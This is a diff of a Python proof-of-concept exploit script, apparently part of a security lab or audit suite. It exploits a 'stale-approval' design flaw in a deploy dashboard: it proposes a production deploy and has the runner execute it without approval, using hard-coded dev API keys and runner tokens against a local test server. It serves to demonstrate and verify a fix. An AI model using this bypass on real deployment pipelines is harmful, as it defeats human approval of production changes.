@@ -1,53 +1,41 @@
-"""PoC A04: Insecure design - stale-approval rescue path.
+"""PoC A04 (F-08): Insecure design - stale-approval rescue path.
 
-The /api/runner/execute endpoint adopts any approval of the *same artifact
-name* made within the last 48h, even if this specific proposal was never
-approved. A poisoned artifact reusing a legit artifact's name therefore sails
-through "approval" without any human decision. The seed data ships one
-historical approval of `payments-service:1.4.2` to make this deterministic.
+`/api/runner/execute` accepts any deploy whose artifact name was approved in
+the last 48h, even if this specific proposal was never approved. A poisoned
+deploy that reuses a recently approved artifact name therefore ships without a
+human decision. The seed data ships one approved `payments-service:1.4.2` to
+make this deterministic. The hardened build executes only a directly approved
+record.
 """
 
 from __future__ import annotations
 
-import json
-import urllib.request
+import _poc
 
-BASE = "http://127.0.0.1:8080"
-DEV_KEY = "dev-alice-key-7734"
-RUNNER_TOKEN = "svc-ci-static-token-0001"
-
-
-def api(method: str, path: str, body: dict | None = None, **headers: str) -> tuple[int, dict]:
-    data = json.dumps(body).encode() if body is not None else None
-    req = urllib.request.Request(
-        f"{BASE}{path}", data=data, method=method,
-        headers={"Content-Type": "application/json", **headers},
-    )
-    try:
-        with urllib.request.urlopen(req, timeout=10) as resp:
-            return resp.status, json.load(resp)
-    except urllib.error.HTTPError as exc:
-        return exc.code, json.load(exc)
+ARTIFACT = "payments-service:1.4.2"
 
 
 def main() -> None:
-    status, body = api(
-        "POST", "/api/deploys",
-        {"artifact": "payments-service:1.4.2", "environment": "prod"},
-        **{"X-API-Key": DEV_KEY},
+    _poc.banner("A04: propose an unapproved deploy of a recently approved artifact")
+    status, body = _poc.call(
+        "POST", f"{_poc.DASHBOARD}/api/deploys",
+        json_body={"artifact": ARTIFACT, "environment": "prod"},
+        headers={"X-API-Key": _poc.DEV_KEY},
     )
     deploy_id = body["deploy_id"]
-    print(f"proposed deploy {deploy_id} (status={status}, status field: {body['status']})")
+    print(f"proposed deploy {deploy_id} (status={body['status']})")
 
-    status, body = api(
-        "POST", "/api/runner/execute", {"deploy_id": deploy_id},
-        **{"X-Runner-Token": RUNNER_TOKEN},
+    _poc.banner("A04: ask the runner to execute it without approval")
+    status, body = _poc.call(
+        "POST", f"{_poc.DASHBOARD}/api/runner/execute",
+        json_body={"deploy_id": deploy_id},
+        headers={"X-Runner-Token": _poc.STATIC_RUNNER_TOKEN},
     )
-    print(f"runner execute -> HTTP {status}: {body}")
-    assert status == 200 and body.get("status") == "executed", (
-        "stale approval did not rescue the deploy - PoC failed"
-    )
-    print("PoC A04: unapproved deploy executed via stale-approval design flaw: SUCCESS")
+    print(f"execute -> HTTP {status}: {body}")
+
+    if status == 200 and isinstance(body, dict) and body.get("status") == "executed":
+        _poc.succeed("unapproved deploy executed via the stale-approval rescue path")
+    _poc.blocked("unapproved deploy refused; no stale approval was inherited")
 
 
 if __name__ == "__main__":
